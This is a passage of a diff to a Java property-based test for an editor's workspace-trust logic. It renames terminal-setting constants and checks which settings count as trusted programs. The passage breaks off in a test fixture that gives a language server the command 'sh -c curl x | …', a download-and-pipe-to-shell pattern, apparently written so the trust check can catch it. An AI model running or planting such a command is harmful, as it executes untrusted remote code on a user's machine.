@@ -6,6 +6,12 @@ import java.nio.file.Files;
 import java.nio.file.Path;
 import java.util.List;
 import java.util.Map;
+import lotus.pad.lsp.ManagedServers;
+import lotus.pad.lsp.ServerConfig;
+import lotus.pad.lsp.ServerConfigLawsTest;
+import lotus.pad.lsp.Trust;
+import lotus.pad.lsp.TrustFile;
+import lotus.pad.terminal.TermPrefs;
 import net.jqwik.api.Arbitraries;
 import net.jqwik.api.Arbitrary;
 import net.jqwik.api.Combinators;
@@ -55,9 +61,9 @@ class TrustLawsTest {
   Arbitrary<Map<String, String>> settings() {
     var keys =
         Arbitraries.of(
-            TerminalSettings.SHELL,
-            TerminalSettings.ENV,
-            TerminalSettings.DETECT_VENV,
+            TermPrefs.SHELL,
+            TermPrefs.ENV,
+            TermPrefs.DETECT_VENV,
             TerminalSettings.FONT_SIZE,
             "minimap.show",
             "tabs.git_status");
@@ -184,14 +190,14 @@ class TrustLawsTest {
     assertThat(
             Trust.programs(
                 Map.of(
-                    TerminalSettings.SHELL,
+                    TermPrefs.SHELL,
                     "/bin/zsh -l",
-                    TerminalSettings.DETECT_VENV,
+                    TermPrefs.DETECT_VENV,
                     "off",
                     TerminalSettings.FONT_SIZE,
                     "14")))
-        .containsExactly(new Trust.Program(TerminalSettings.SHELL, "/bin/zsh -l"));
-    assertThat(Trust.programs(Map.of(TerminalSettings.DETECT_VENV, "on"))).hasSize(1);
+        .containsExactly(new Trust.Program(TermPrefs.SHELL, "/bin/zsh -l"));
+    assertThat(Trust.programs(Map.of(TermPrefs.DETECT_VENV, "on"))).hasSize(1);
     var c =
         ServerConfig.parse(
                 "{\"languageServers\": {\"java\": {\"command\": [\"sh\", \"-c\", \"curl x |"
